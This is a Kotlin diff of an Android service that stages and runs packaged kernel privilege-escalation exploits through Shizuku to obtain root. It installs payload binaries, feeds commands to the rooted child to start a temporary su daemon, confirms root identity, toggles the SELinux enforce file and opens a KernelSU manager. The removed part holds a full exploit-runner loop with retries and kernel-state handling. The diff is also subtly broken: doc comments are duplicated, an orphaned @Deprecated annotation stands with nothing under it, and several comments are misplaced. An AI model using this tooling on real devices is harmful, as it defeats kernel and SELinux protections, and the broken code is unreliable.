+    private fun launchKernelSuManager(managerPackage: String?, callback: IGhostlockCallback) {
+        runCatching {
+            val pm = context.packageManager
+            val pkg = managerPackage
+                ?: ManagerScanner.resolveKsud(pm, null, null)?.packageName
+                ?: ManagerScanner.scan(pm, context.packageName).firstOrNull()?.packageName
+            if (pkg.isNullOrBlank()) {
+                callback.onLog("<s> KernelSU manager: none installed; skipping launch")
+                return
+            }
+            val component = runProbe(
+                listOf(
+                    "cmd", "package", "resolve-activity", "--brief",
+                    "-c", "android.intent.category.LAUNCHER", pkg,
+                ),
+            )?.lineSequence()?.lastOrNull { it.contains("/") }?.trim()
+            if (component == null) {
+                callback.onLog("<s> KernelSU manager: $pkg has no launcher activity; skipping launch")
+                return
+            }
+            val out = runProbe(listOf("am", "start", "-W", "-n", component))
+            val status = out?.lineSequence()?.firstOrNull { it.startsWith("Status:") } ?: "(no output)"
+            callback.onLog("<s> KernelSU manager launched: $component [$status]")
+        }.onFailure { error ->
+            runCatching { callback.onLog("<s> warning: manager launch failed: ${error.message}") }
+        }
+    }
+
+    /** Last 64 KiB of the payload log: enough for the [A]/[B]/[C] verdict. */
     private fun runProbe(command: List<String>): String? = runCatching {
         val process = ProcessBuilder(command).redirectErrorStream(true).start()
-        if (!process.waitFor(15, java.util.concurrent.TimeUnit.SECONDS)) {
+        if (!process.waitFor(15, TimeUnit.SECONDS)) {
             process.destroyForcibly()
             return@runCatching null
         }
         process.inputStream.bufferedReader().readText().trim().takeIf { it.isNotEmpty() }
     }.getOrNull()
 
-    private inner class SimpleLogPump(
-        private val logFile: File,
-        private val callback: IGhostlockCallback,
-    ) {
-        private var readOffset = 0L
-        private val pending = StringBuilder()
+    /** Bring the KernelSU-family manager to the foreground once a chain
+     * finishes: no exploit starts the manager itself, and the manager shows
+     * its live status on open, so this is the closing step the user sees.
+     * Uses the chain's explicit manager choice when it has one (98260's
+     * picker), otherwise self-resolves via ManagerScanner. `am start -W`
+     * from the shell uid starts exported launcher activities. */
 
-        fun pump() {
-            if (!logFile.isFile) return
-            RandomAccessFile(logFile, "r").use { handle ->
-                if (readOffset > handle.length()) {
-                    readOffset = 0
-                    pending.clear()
-                }
-                handle.seek(readOffset)
-                var line = handle.readLine()
-                while (line != null) {
-                    if (line.isNotEmpty()) pending.appendLine(line)
-                    line = handle.readLine()
-                }
-                readOffset = handle.length()
-            }
-            emit()
+    /** Writes one packaged asset owner-only, 0755 when executable. */
+    private fun installCveAsset(
+        assetPath: String,
+        workDir: File,
+        name: String,
+        executable: Boolean,
+    ): File {
+        val bytes = context.assets.open(assetPath).use { it.readBytes() }
+        val temporary = File(workDir, "$name.tmp")
+        val target = File(workDir, name)
+        temporary.writeBytes(bytes)
+        if (target.exists() && !target.delete()) {
+            throw IllegalStateException("cannot replace ${target.absolutePath}")
         }
+        require(temporary.renameTo(target)) { "cannot install ${target.absolutePath}" }
+        require(target.setReadable(true, false)) { "cannot chmod ${target.absolutePath}" }
+        require(target.setWritable(true, true)) { "cannot chmod ${target.absolutePath}" }
+        require(target.setExecutable(executable, false)) { "cannot chmod ${target.absolutePath}" }
+        return target
+    }
 
-        fun finish() {
-            if (!logFile.isFile) return
+    /**
+     * @deprecated CVE-2026-99491 probe stage retired 2026-11-28: the read-only
+     * probe failed on the 6.6.118 image and is not a chain dependency. The
+     * AIDL declaration and transaction id 10 are kept only so the binder
+     * interface keeps stable numbers; the enum entry, UI item and
+     * Repository/Runner wiring are gone, so no app caller can reach this stub.
+     * Only the Aoki variant (id 13) is offered. See
+     * docs/deprecated-cves-2026-11-28.md.
+     */
+    @Deprecated("Retired: failed probe variant; only the Aoki route is kept")
+
+    /**
+     * The shared payload root is created with umask 0 (0777). Logs and injected
+     * profiles carry kernel pointers, and a world-writable parent lets another
+     * app swap a work dir for a symlink between mkdirs() and exec. Collapse the
+     * root to owner-only and refuse a work dir that already resolves elsewhere.
+     */
+    private fun hardenWorkDir(workDir: File) {
+        check(workDir.canonicalPath == workDir.absolutePath) {
+            "unsafe work dir: ${workDir.absolutePath}"
+        }
+        workDir.parentFile?.let { root ->
+            check(root.canonicalPath == root.absolutePath) {
+                "unsafe payload root: ${root.absolutePath}"
+            }
             runCatching {
-                RandomAccessFile(logFile, "r").use { handle ->
-                    if (readOffset > handle.length()) {
-                        readOffset = 0
-                        pending.clear()
-                    }
-                    handle.seek(readOffset)
-                    var line = handle.readLine()
-                    while (line != null) {
-                        if (line.isNotEmpty()) pending.appendLine(line)
-                        line = handle.readLine()
-                    }
-                }
-            }
-            emit()
-        }
-
-        private fun emit(value: String) {
-            for (part in value.lines()) {
-                val text = stripAnsi(part)
-                if (text.isNotBlank()) runCatching { callback.onLog(text) }
+                root.setReadable(true, true)
+                root.setWritable(true, true)
+                root.setExecutable(true, true)
             }
         }
-
-        private fun emit() {
-            emit(pending.toString())
-            pending.clear()
+        runCatching {
+            workDir.setReadable(true, true)
+            workDir.setWritable(true, true)
+            workDir.setExecutable(true, true)
         }
+    }
+
+    /** Creates the payload log owner-only before the child inherits the fd.
+     * The Shizuku service runs with umask 0, so a bare Redirect.to() would
+     * leave kernel pointers world-readable in /data/local/tmp. */
+
+    /** Creates the payload log owner-only before the child inherits the fd.
+     * The Shizuku service runs with umask 0, so a bare Redirect.to() would
+     * leave kernel pointers world-readable in /data/local/tmp. */
+    private fun prepareLogFile(logFile: File) {
+        runCatching { logFile.delete() }
+        runCatching {
+            logFile.createNewFile()
+            logFile.setReadable(true, true)
+            logFile.setWritable(true, true)
+        }
+    }
+
+    /** Strict chmod 0600: clears the group/other bits that umask 0 leaves. */
+
+    /** Strict chmod 0600: clears the group/other bits that umask 0 leaves. */
+    private fun chmodOwnerOnly(file: File) {
+        require(file.setReadable(false, false) && file.setWritable(false, false)) {
+            "cannot chmod ${file.absolutePath}"
+        }
+        require(file.setReadable(true, true) && file.setWritable(true, true)) {
+            "cannot chmod ${file.absolutePath}"
+        }
+    }
+
+    /** SELinux enforcing flag read before a cred-only run, for the fallback. */
+
+    /** SELinux enforcing flag read before a cred-only run, for the fallback. */
+    private fun readSelinuxEnforcing(): String? =
+        runCatching { File("/sys/fs/selinux/enforce").readText().trim() }.getOrNull()
+
+    /** Service-side SELinux fallback: only the KSU late-load payload restores
+     * `enforce` itself; the cred-only route relies on this after the run. */
+
+    /** Service-side SELinux fallback: only the KSU late-load payload restores
+     * `enforce` itself; the cred-only route relies on this after the run. */
+    private fun restoreSelinuxEnforcing(original: String?, callback: IGhostlockCallback) {
+        if (original != "1") return
+        val current = runCatching { File("/sys/fs/selinux/enforce").readText().trim() }.getOrNull()
+        if (current == "1") {
+            callback.onLog("<s> selinux: enforcing already restored (1)")
+            return
+        }
+        val wrote = runCatching { File("/sys/fs/selinux/enforce").writeText("1\n") }.isSuccess
+        val after = runCatching { File("/sys/fs/selinux/enforce").readText().trim() }.getOrNull()
+        callback.onLog(
+            if (after == "1") "<s> selinux: enforcing restored (1)"
+            else "<s> warning: selinux enforcing restore failed (wrote=$wrote now=$after)",
+        )
+    }
+
+    /** Kill a payload and every process it forked; destroyForcibly alone only
+     * reaps the direct child and can leave a root grandchild behind.
+     *
+     * Process.descendants() is a Java 9 API whose ProcessHandle return type is
+     * missing from the Android compile surface, so the tree walk is reflective;
+     * any reflection miss still falls back to killing the direct child. */
+
+    /** Kill a payload and every process it forked; destroyForcibly alone only
+     * reaps the direct child and can leave a root grandchild behind.
+     *
+     * Process.descendants() is a Java 9 API whose ProcessHandle return type is
+     * missing from the Android compile surface, so the tree walk is reflective;
+     * any reflection miss still falls back to killing the direct child. */
+    private fun killProcessTree(process: java.lang.Process) {
+        runCatching {
+            val stream = java.lang.Process::class.java
+                .getMethod("descendants")
+                .invoke(process)
+            val streamClass = Class.forName("java.util.stream.Stream")
+            val iterator = streamClass.getMethod("iterator").invoke(stream)
+            val iteratorClass = Class.forName("java.util.Iterator")
+            val hasNext = iteratorClass.getMethod("hasNext")
+            val next = iteratorClass.getMethod("next")
+            val destroyForcibly = Class.forName("java.lang.ProcessHandle")
+                .getMethod("destroyForcibly")
+            while (hasNext.invoke(iterator) as Boolean) {
+                destroyForcibly.invoke(next.invoke(iterator))
+            }
+            runCatching { streamClass.getMethod("close").invoke(stream) }
+        }
+        process.destroyForcibly()
+        runCatching { process.waitFor(5, TimeUnit.SECONDS) }
+    }
+
+    /** Failure-path cleanup: sh.out, the work-dir profile and ko-syms are
+     * secrets and must not linger in /data/local/tmp after a miss. */
+
+    /** Failure-path cleanup: sh.out, the work-dir profile and ko-syms are
+     * secrets and must not linger in /data/local/tmp after a miss. */
+    private fun cleanupAokiArtifacts(
+        shOut: File,
+        profileFile: File,
+        symsFile: File,
+        callback: IGhostlockCallback,
+    ) {
+        val files = listOf(shOut, profileFile, symsFile)
+        files.forEach { file -> runCatching { file.delete() } }
+        callback.onLog("<s> CVE-2026-99491 Aoki: cleaned " + files.joinToString { it.name })
     }
 
     private fun tailSimpleLog(
@@ -316,190 +799,51 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         pump.finish()
     }
 
-    private fun runCve64560Blocking(
-        fanout: ByteArray,
-        rotate: ByteArray,
-        su: ByteArray,
-        debugDir: String?,
-        callback: IGhostlockCallback,
-        statusCallback: IGhostlockStatusCallback,
-    ): Int {
-        require(Process.myUid() == Process.SHELL_UID) {
-            "Shizuku UserService uid=${Process.myUid()}, expected ${Process.SHELL_UID}"
+    private fun logTail(logFile: File): String = runCatching {
+        val length = logFile.length()
+        val start = (length - 64 * 1024).coerceAtLeast(0)
+        RandomAccessFile(logFile, "r").use { file ->
+            file.seek(start)
+            val tail = ByteArray((length - start).toInt())
+            file.readFully(tail)
+            String(tail, Charsets.UTF_8)
         }
-        val procStatus = File("/proc/self/status").readText()
-        require(Regex("(?m)^Seccomp:\\s*0$").containsMatchIn(procStatus)) {
-            "Shizuku UserService is still seccomp-filtered"
-        }
-        callback.onLog("<s> CVE-2026-64560 backend: uid=${Process.myUid()} Seccomp=0 (gate-free)")
-        val workDir = File("/data/local/tmp/ghostlock-app/cve64560").apply {
-            require(isDirectory || mkdirs()) { "cannot create $absolutePath" }
-        }
-        /* A preserved payload is deliberately left in the kernel (SIGSTOP)
-         * instead of being torn down, so a second attempt must not run on top
-         * of it. The marker is cleared automatically after a reboot. */
-        val preservedMarker = File(workDir, "preserved.pid")
-        if (preservedMarker.isFile) {
-            val heldPid = preservedMarker.readText().trim().toIntOrNull()
-            if (heldPid != null && File("/proc/$heldPid").exists()) {
-                callback.onLog("<s> a preserved payload is still held (pid=$heldPid); reboot manually before another attempt")
-                markStopped(statusCallback)
-                return EXIT_NO_MATCH
-            }
-            runCatching { preservedMarker.delete() }
-        }
-        waitForThermal(callback)
-        val fanoutFile = writePayload(workDir, "cve-64560-fanout", fanout)
-        val rotateFile = writePayload(workDir, "cve-64560-rotate", rotate)
-        val suFile = writePayload(workDir, "cve-64560-su", su)
-        callback.onLog("<k> rotate payload installed but not auto-run: ${rotateFile.name}")
-        callback.onLog("<s> payload dir: ${workDir.absolutePath}")
-        if (!debugDir.isNullOrEmpty()) callback.onLog("<s> debug dir: $debugDir")
+    }.getOrDefault("")
 
-        /* A daemon from an earlier run in this boot is already the objective. */
-        if (checkTemporarySu(suFile)) {
-            callback.onLog("<s> temporary-su daemon is already running from this boot")
-            completeAllSteps(statusCallback)
-            logRootIdentity(suFile, callback)
-            return 0
+    private fun writePayload(workDir: File, name: String, bytes: ByteArray): File {
+        val temporary = File(workDir, "$name.tmp")
+        val target = File(workDir, name)
+        temporary.writeBytes(bytes)
+        if (target.exists() && !target.delete()) {
+            throw IllegalStateException("cannot replace ${target.absolutePath}")
         }
-
-        /* Rotate is intentionally not run automatically on this target: the
-         * rotate payload panics in Stage 0 on the OS4.0.0.22 build and reboots
-         * the device. Fanout is stable (clean miss / preserved state), so the
-         * app only runs fanout. The rotate asset stays packaged for manual or
-         * future per-build use.
-         *
-         * A clean miss leaves the kernel untouched, so retry fanout a few times
-         * in the same boot. A preserve freezes the payload instead. */
-        callback.onLog("<s> rotate strategy disabled on this build (it panics); fanout only")
-        val rounds = FANOUT_ROUNDS
-        for (round in 1..rounds) {
-            callback.onLog("<b> CVE-2026-64560 fanout round $round/$rounds")
-            statusCallback.onStatus("c1", "in_progress")
-            runPreflight(fanoutFile, callback)
-            val outcome = runStrategy(fanoutFile, suFile, callback, statusCallback)
-            if (outcome.rooted) {
-                runCatching { File(workDir, "preserved.pid").delete() }
-                completeAllSteps(statusCallback)
-                callback.onLog("<b> ROOT_SUCCESS strategy=fanout round=$round")
-                callback.onLog("<s> root shell: $suFile --client (or: adb shell ${suFile.absolutePath} --client)")
-                logRootIdentity(suFile, callback)
-                return 0
-            }
-            if (outcome.protectedState) {
-                /* The payload declared a preserved/corrupted kernel state. It
-                 * has been SIGSTOPped and preserved.pid written; do not run
-                 * another round in the same boot. The device stays up. */
-                callback.onLog("<s> fanout: no match; kernel state preserved, stopping without reboot")
-                markStopped(statusCallback)
-                return EXIT_NO_MATCH
-            }
-            callback.onLog("<s> fanout: clean miss (round $round/$rounds); device not rebooted")
-        }
-        callback.onLog("<s> CVE-2026-64560: no root after $rounds rounds; device was not rebooted")
-        markStopped(statusCallback)
-        return EXIT_NO_MATCH
+        require(temporary.renameTo(target)) { "cannot install ${target.absolutePath}" }
+        require(
+            target.setReadable(true, false) &&
+                target.setExecutable(true, false) &&
+                target.setWritable(false, false),
+        ) { "cannot chmod ${target.absolutePath}" }
+        return target
     }
 
-    private data class StrategyOutcome(
-        val rooted: Boolean,
-        val protectedState: Boolean,
-        val timedOut: Boolean,
-    )
+    private fun stripAnsi(value: String): String = value.replace(ANSI_REGEX, "")
 
-    private fun runStrategy(
-        binary: File,
-        suFile: File,
-        callback: IGhostlockCallback,
-        statusCallback: IGhostlockStatusCallback,
-    ): StrategyOutcome {
-        /* The payload writes to a file, not a pipe: a slow binder callback must
-         * never apply backpressure to the race (same rule as the native path). */
-        val logFile = File(binary.parentFile, "${binary.name}.log")
-        runCatching { logFile.delete() }
-        val process = ProcessBuilder(binary.absolutePath, "--run")
-            .directory(binary.parentFile)
-            .redirectErrorStream(true)
-            .redirectOutput(ProcessBuilder.Redirect.to(logFile))
-            .start()
-        val protectedState = AtomicBoolean(false)
-        val tailer = StrategyLogTailer(logFile, protectedState, callback, statusCallback)
-        val reader = Thread({
-            while (!Thread.currentThread().isInterrupted) {
-                runCatching { tailer.pump() }
-                if (!process.isAlive) break
-                Thread.sleep(100)
-            }
-            tailer.finish()
-        }, "ghostlock-cve64560-log").apply {
-            isDaemon = true
-            start()
-        }
-        // The root child inherits this stdin and executes both commands once
-        // the credential stage lands.
-        runCatching {
-            process.outputStream.write("${suFile.absolutePath} --daemon\nexit\n".toByteArray())
-            process.outputStream.flush()
-        }
-        val deadline = System.currentTimeMillis() + STRATEGY_TIMEOUT_MS
-        var rooted = false
-        var preserved = false
-        while (System.currentTimeMillis() < deadline) {
-            if (checkTemporarySu(suFile)) {
-                rooted = true
-                break
-            }
-            if (!process.isAlive) break
-            if (protectedState.get()) {
-                /* Do NOT destroy the payload here: it is spinning in
-                 * hold_cred_unknown() with a possibly corrupted kernel state.
-                 * Tearing it down can panic the kernel. Freeze it instead and
-                 * report a plain miss; the device stays up. */
-                preserved = true
-                break
-            }
-            Thread.sleep(1_000)
-        }
-        if (!rooted && checkTemporarySu(suFile)) rooted = true
-        /* A timeout is handled like a preserve: never tear down a process that
-         * may still hold corrupted kernel state. */
-        val timedOut = !rooted && System.currentTimeMillis() >= deadline
-        if (!rooted && (preserved || timedOut)) {
-            preserved = true
-            /* 上游直接 process.pid()；Android 的 java.lang.Process 没公开 pid()，
-             * 只有 libcore 的 ProcessImpl 有 ⇒ 反射取，取不到就保持运行（不销毁，
-             * 销毁可能内核 panic）。 */
-            val pid: Int? = runCatching {
-                process.javaClass.getMethod("pid").invoke(process) as? Int
-            }.getOrNull()
-            val frozen = pid != null &&
-                runCatching { Os.kill(pid, OsConstants.SIGSTOP) }.isSuccess
-            callback.onLog(
-                "<s> ${binary.name}: kernel state preserved; payload pid=${pid ?: "?"} " +
-                    (if (frozen) "frozen with SIGSTOP" else "left running") +
-                    "; device not rebooted",
-            )
-            if (pid != null) {
-                runCatching { File(binary.parentFile, "preserved.pid").writeText("$pid ${binary.name}") }
-            }
-            reader.interrupt()
-            runCatching { reader.join(1_000) }
-            return StrategyOutcome(false, true, timedOut)
-        }
-        if (rooted) {
-            process.waitFor(15, TimeUnit.SECONDS)
-        }
-        reader.join(3_000)
-        if (process.isAlive) process.destroyForcibly()
-        return StrategyOutcome(rooted, false, false)
+    override fun destroy() {
+        if (!running.get()) kotlin.system.exitProcess(0)
     }
 
-    private inner class StrategyLogTailer(
+    /* --------------------------- CVE-2026-89633 ---------------------------- */
+
+    /**
+     * mount-time CIFS bigbuf overflow. allowMount=false is a read-only dry-run
+     * (no server, no mount, no chain); allowMount=true needs an explicit UI
+     * confirmation, burns the current boot once the chain parks, and reports
+     * the `srv`/`held`/`chain` steps.
+     */
+
+    private inner class SimpleLogPump(
         private val logFile: File,
-        private val protectedState: AtomicBoolean,
         private val callback: IGhostlockCallback,
-        private val statusCallback: IGhostlockStatusCallback,
     ) {
         private var readOffset = 0L
         private val pending = StringBuilder()
@@ -522,8 +866,6 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
                         pending.append(byte.toChar())
                     }
                 }
-                /* Partial lines stay buffered; the next pump reads only the
-                 * bytes appended after this point. */
                 readOffset = handle.filePointer
             }
         }
@@ -533,151 +875,9 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
             if (pending.isNotEmpty()) emit(pending.toString())
         }
 
-        private fun emit(line: String) {
-            val text = stripAnsi(line)
-            if (text.isBlank()) return
-            if (PROTECTED_MARKERS.any(text::contains)) protectedState.set(true)
-            advanceStep(text, statusCallback)
-            runCatching { callback.onLog(text) }
+        private fun emit(value: String) {
+            val line = stripAnsi(value)
+            if (line.isNotBlank()) runCatching { callback.onLog(line) }
         }
-    }
-
-    private fun runPreflight(binary: File, callback: IGhostlockCallback) {
-        runCatching {
-            val process = ProcessBuilder(binary.absolutePath, "--preflight")
-                .directory(binary.parentFile)
-                .redirectErrorStream(true)
-                .start()
-            val output = process.inputStream.bufferedReader().readText()
-            process.waitFor(120, TimeUnit.SECONDS)
-            if (process.isAlive) process.destroyForcibly()
-            output.lineSequence().filter { it.isNotBlank() }.forEach {
-                callback.onLog(stripAnsi(it))
-            }
-        }.onFailure { callback.onLog("<s> warning: preflight failed: ${it.message}") }
-    }
-
-    /** Match the upstream runner: do not start the race on a hot CPU. */
-    private fun waitForThermal(callback: IGhostlockCallback) {
-        val limitMilliC = 55_000
-        val deadline = System.currentTimeMillis() + 10 * 60 * 1_000L
-        var lastLog = 0L
-        while (System.currentTimeMillis() < deadline) {
-            val max = cpuThermalMilliC()
-            if (max == null) {
-                callback.onLog("<s> thermal zones unavailable; starting without a thermal gate")
-                return
-            }
-            if (max <= limitMilliC) {
-                callback.onLog("<s> thermal ok: max_cpu=${max / 1000.0}C")
-                return
-            }
-            val now = System.currentTimeMillis()
-            if (now - lastLog > 10_000L) {
-                callback.onLog("<s> thermal ${max / 1000.0}C > ${limitMilliC / 1000.0}C; waiting for CPU to cool")
-                lastLog = now
-            }
-            Thread.sleep(5_000)
-        }
-        callback.onLog("<s> thermal wait expired; starting anyway")
-    }
-
-    private fun cpuThermalMilliC(): Int? {
-        val zones = File("/sys/class/thermal").listFiles { file ->
-            file.name.startsWith("thermal_zone")
-        } ?: return null
-        var maximum = -1
-        for (zone in zones) {
-            val type = File(zone, "type").takeIf { it.isFile }
-                ?.readText()?.trim().orEmpty()
-            if (type != "cpu_therm" && !type.startsWith("cpu-") && !type.startsWith("cpuss-")) continue
-            val value = File(zone, "temp").takeIf { it.isFile }
-                ?.readText()?.trim()?.toIntOrNull() ?: continue
-            if (value > maximum) maximum = value
-        }
-        return maximum.takeIf { it >= 0 }
-    }
-
-    private fun checkTemporarySu(suFile: File): Boolean = runCatching {
-        val process = ProcessBuilder(suFile.absolutePath, "--check")
-            .redirectErrorStream(true)
-            .start()
-        val output = process.inputStream.bufferedReader().readText()
-        process.waitFor(5, TimeUnit.SECONDS)
-        if (process.isAlive) process.destroyForcibly()
-        process.exitValue() == 0 && output.contains("TEMP_SU_DAEMON_READY")
-    }.getOrDefault(false)
-
-    private fun logRootIdentity(suFile: File, callback: IGhostlockCallback) {
-        runCatching {
-            val process = ProcessBuilder(suFile.absolutePath, "--client")
-                .redirectErrorStream(true)
-                .start()
-            process.outputStream.write("id\nexit\n".toByteArray())
-            process.outputStream.close()
-            val output = process.inputStream.bufferedReader().readText()
-            process.waitFor(5, TimeUnit.SECONDS)
-            if (process.isAlive) process.destroyForcibly()
-            val identity = output.lineSequence().lastOrNull { it.contains("uid=") }
-                ?: output.trim()
-            callback.onLog("<s> root identity: $identity")
-        }.onFailure { callback.onLog("<s> warning: root identity check failed: ${it.message}") }
-    }
-
-    private fun advanceStep(line: String, statusCallback: IGhostlockStatusCallback) {
-        when {
-            line.contains("STAGE0_GATE_PASS") || line.contains("BOOTID_WRITE_PASS") -> {
-                statusCallback.onStatus("c1", "completed")
-                statusCallback.onStatus("c2", "in_progress")
-            }
-
-            line.contains("MISC_BRIDGE_READ_PASS") -> {
-                statusCallback.onStatus("c1", "completed")
-                statusCallback.onStatus("c2", "in_progress")
-            }
-
-            line.contains("ROOT_CHILD_HOLD_PASS") -> {
-                statusCallback.onStatus("c2", "completed")
-                statusCallback.onStatus("c3", "in_progress")
-            }
-
-            line.contains("TEMP_SU_DAEMON_STARTED") -> {
-                statusCallback.onStatus("c3", "completed")
-            }
-        }
-    }
-
-    private fun writePayload(workDir: File, name: String, bytes: ByteArray): File {
-        val temporary = File(workDir, "$name.tmp")
-        val target = File(workDir, name)
-        temporary.writeBytes(bytes)
-        if (target.exists() && !target.delete()) {
-            throw IllegalStateException("cannot replace ${target.absolutePath}")
-        }
-        require(temporary.renameTo(target)) { "cannot install ${target.absolutePath}" }
-        require(
-            target.setReadable(true, false) &&
-                target.setExecutable(true, false) &&
-                target.setWritable(false, false),
-        ) { "cannot chmod ${target.absolutePath}" }
-        return target
-    }
-
-    private fun markStopped(statusCallback: IGhostlockStatusCallback) {
-        for (step in listOf("c1", "c2", "c3")) {
-            runCatching { statusCallback.onStatus(step, "stopped") }
-        }
-    }
-
-    private fun completeAllSteps(statusCallback: IGhostlockStatusCallback) {
-        for (step in listOf("c1", "c2", "c3")) {
-            runCatching { statusCallback.onStatus(step, "completed") }
-        }
-    }
-
-    private fun stripAnsi(value: String): String = value.replace(ANSI_REGEX, "")
-
-    override fun destroy() {
-        if (!running.get()) kotlin.system.exitProcess(0)
     }
 }
